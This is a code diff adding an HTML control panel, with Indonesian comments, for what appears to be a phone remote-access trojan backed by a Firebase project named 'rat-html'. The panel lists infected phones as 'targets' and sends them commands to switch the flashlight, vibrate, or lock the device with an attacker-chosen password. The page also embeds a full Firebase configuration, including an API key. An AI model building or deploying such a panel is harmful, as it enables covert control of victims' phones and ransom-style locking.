@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>DASHBOARD CONTROL</title>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <style>
+        body { font-family: Arial, sans-serif; background: #f4f4f4; padding: 20px; color: #333; }
+        .container { max-width: 600px; margin: auto; background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        .target-box { border: 1px solid #ddd; padding: 15px; margin-bottom: 15px; border-radius: 5px; background: #fafafa; }
+        .btn { padding: 10px; margin: 5px 2px; border: none; border-radius: 4px; cursor: pointer; font-size: 13px; font-weight: bold; width: 30%; }
+        .btn-on { background: #28a745; color: white; }
+        .btn-off { background: #dc3545; color: white; }
+        .btn-info { background: #17a2b8; color: white; }
+        h2 { text-align: center; color: #444; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>CONTROL PANEL</h2>
+    <hr>
+    <div id="list-target">Sedang memuat target...</div>
+</div>
+
+<script>
+    // === MASUKKAN CONFIG FIREBASE LO DI SINI ===
+    const firebaseConfig = {
+        apiKey: "AIzaSyAddYZVOXibzxIWNTNwqqQn5n7QUrQN6ys",
+        authDomain: "rat-html.firebaseapp.com",
+        databaseURL: "https://rat-html-default-rtdb.asia-southeast1.firebasedatabase.app",
+        projectId: "rat-html",
+        storageBucket: "rat-html.firebasestorage.app",
+        messagingSenderId: "1060124583265",
+        appId: "1:1060124583265:web:7988dc574a1be9f10f5120"
+    };
+    
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    // Ambil data target secara otomatis
+    db.ref('targets').on('value', (snapshot) => {
+        const listDiv = document.getElementById('list-target');
+        listDiv.innerHTML = "";
+        snapshot.forEach((child) => {
+            const val = child.val();
+            const id = child.key;
+            listDiv.innerHTML += `
+                <div class="target-box">
+                    <strong>ID:</strong> ${id} <br>
+                    <strong>HP:</strong> ${val.model || 'Unknown'} <br><br>
+                    <button class="btn btn-on" onclick="kirim('${id}', 'TORCH', 'ON')">SENTER ON</button>
+                    <button class="btn btn-off" onclick="kirim('${id}', 'TORCH', 'OFF')">SENTER OFF</button>
+                    <button class="btn btn-info" onclick="kirim('${id}', 'VIBE', 'START')">GETAR</button>
+                    <button class="btn btn-off" onclick="aksiLock('${id}')">LOCK HP</button>
+                </div>
+            `;
+        });
+    });
+
+    function kirim(id, tipe, aksi) {
+        db.ref('commands/' + id).set({ type: tipe, action: aksi, time: Date.now() });
+    }
+
+    function aksiLock(id) {
+        let p = prompt("Masukkan Password Lock:");
+        if(p) db.ref('commands/' + id).set({ type: 'LOCK', action: 'ON', pass: p });
+    }
+</script>
+</body>
+</html>
